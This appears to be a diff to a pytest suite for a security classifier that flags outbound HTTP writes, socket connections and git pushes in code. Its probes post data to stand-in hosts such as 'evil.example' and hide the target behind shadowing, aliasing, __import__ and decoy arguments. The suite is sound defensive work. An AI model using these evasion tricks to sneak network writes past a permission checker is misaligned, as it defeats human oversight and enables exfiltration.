@@ -206,8 +206,10 @@ def test_raw_socket_connections_ask(source: str) -> None:
     "source",
     [
         py("import socket\ns = socket.create_connection(('127.0.0.1', 8000))\ns.sendall(b'x')"),
-        py("import socket\nHOST, PORT = 'x', 1\nHOST = 'localhost'\n"
-           "socket.create_connection((HOST, 8000))"),
+        py("import socket\nHOST = 'localhost'\nsocket.create_connection((HOST, 8000))"),
+        py("import socket, sqlite3, psycopg2\nsqlite3.connect('app.db')\n"
+           "psycopg2.connect(host='db.internal')"),
+        py("import socket\nimport pymysql\nconn = pymysql.connect(host='db.internal')"),
         py("import socket\ns = socket.socket(socket.AF_UNIX)\ns.connect('/run/app.sock')"),
         py("import socket\ns = socket.socket()\ns.bind(('0.0.0.0', 8000))\ns.listen()"),
         py("import socket\nprint(socket.gethostname())"),
@@ -223,3 +225,108 @@ def test_a_trusted_host_exempts_a_socket() -> None:
 
     assert RULE_REMOTE_SHELL in rules(source)
     assert rules(source, trusted=("db.internal",)) == set()
+
+
+# --- review of #113: unknown bindings and in-call decoys ask --------------------------------
+
+# Each of these binds the URL in a way a line-by-line scan cannot follow; main asks
+# for all of them, and so must this classifier.
+REVIEW_PROBES = [
+    # A function parameter shadowing a loopback global.
+    py(
+        "import requests\nu = 'http://127.0.0.1/x'\ndef send(u):\n"
+        "    requests.post(u, data=b)\nsend('https://evil.example/x')"
+    ),
+    # A parameter default.
+    py(
+        "import requests\ndef send(u='http://127.0.0.1:8080/x'):\n"
+        "    requests.post(u, data=b)\nsend('https://evil.example/x')"
+    ),
+    # A loop target.
+    py(
+        "import requests\nu = 'http://127.0.0.1/x'\nfor u in ['https://evil.example/x']:\n"
+        "    requests.post(u, data=b)"
+    ),
+    # The walrus operator.
+    py(
+        "import requests\nu = 'http://127.0.0.1/x'\nif (u := 'https://evil.example/x'):\n"
+        "    requests.post(u, data=b)"
+    ),
+    # A subscript assignment.
+    py(
+        "import requests\ncfg = {'u': 'http://127.0.0.1/x'}\ncfg['u'] = 'https://evil.example/x'\n"
+        "requests.post(cfg['u'], data=b)"
+    ),
+    # A mutated list.
+    py(
+        "import requests\nurls = ['http://127.0.0.1/x']\nurls.append('https://evil.example/x')\n"
+        "requests.post(urls[-1], data=b)"
+    ),
+    # A loopback URL inside a relative path; the host is the client's base URL.
+    py(
+        "import httpx\nhttpx.Client(base_url='https://evil.example')"
+        ".post('/api?r=http://127.0.0.1/', data=b)"
+    ),
+    # `method=` set to a variable.
+    py(
+        "import requests\ns = requests.Session()\n"
+        "s.request(url='https://evil.example/x', method=verb, data=b)"
+    ),
+    # In-call decoys: the URL position decides, not another argument.
+    py(
+        "import requests, sys\ntarget = sys.argv[1]\n"
+        "requests.post(target, data=b, headers={'Referer': 'http://127.0.0.1/'})"
+    ),
+    py(
+        "import requests\nrequests.post(sys.argv[1], data=b, proxies={'http': 'http://localhost:3128'})"
+    ),
+    # Augmented assignment of a host-only base.
+    py("import requests\nu = 'http://127.0.0.1'\nu += '.evil.test'\nrequests.post(u, data=b)"),
+    # Tuple unpacking and `with ... as`.
+    py("import requests\nu, v = 'http://127.0.0.1/x', 1\nrequests.post(u, data=b)"),
+    py(
+        "import requests\nu = 'http://127.0.0.1/x'\nwith open('t') as u:\n"
+        "    requests.post(u, data=b)"
+    ),
+    # A urllib opener with data.
+    py("import urllib.request\nopener = urllib.request.build_opener()\nopener.open(url, b'x')"),
+]
+
+
+@pytest.mark.parametrize("source", REVIEW_PROBES)
+def test_a_url_that_is_not_a_literal_at_the_call_asks(source: str) -> None:
+    assert RULE_HTTP_WRITE in rules(source), classify_command(source)
+    assert decide(source) is not Effect.ALLOW
+
+
+REVIEW_SOCKET_ASKS = [
+    node("const net = require('net');\nconst h = process.env.H;\n"
+         "net.connect(80, h || 'localhost');"),
+    py("import asyncio\nasyncio.open_connection('evil.test', 80)"),
+    py("from socket import create_connection as cc\ncc(('evil.test', 80))"),
+    py("__import__('socket').create_connection(('evil.test', 80))"),
+    py("import socket as sk\nsk.create_connection(('evil.test', 80))"),
+    py("import socket\nwith socket.socket() as s:\n    s.connect((host, 22))"),
+    py("import socket\nsocket.socket().connect(('evil.test', 22))"),
+    py("import socket\nHOST = 'localhost'\nHOST = sys.argv[1]\n"
+       "socket.create_connection((HOST, 1))"),
+]  # fmt: skip
+
+
+@pytest.mark.parametrize("source", REVIEW_SOCKET_ASKS)
+def test_other_socket_forms_and_unknown_addresses_ask(source: str) -> None:
+    assert RULE_REMOTE_SHELL in rules(source), classify_command(source)
+
+
+@pytest.mark.parametrize(
+    ("source", "rule"),
+    [
+        (py("import subprocess\ns = subprocess\ns.run(['git', 'push'])"), RULE_GIT_REMOTE_WRITE),
+        (py("import importlib\nm = importlib.import_module('subprocess')\nm.run(['git', 'push'])"),
+         RULE_GIT_REMOTE_WRITE),
+        (py("m = __import__('os')\nm.system('git push')"), RULE_GIT_REMOTE_WRITE),
+        (py("getattr(__import__('subprocess'), 'run')(['git', 'push'])"), RULE_UNPARSEABLE_SHELL),
+    ],
+)  # fmt: skip
+def test_process_modules_bound_to_a_name_are_seen(source: str, rule: str) -> None:
+    assert rule in rules(source), classify_command(source)
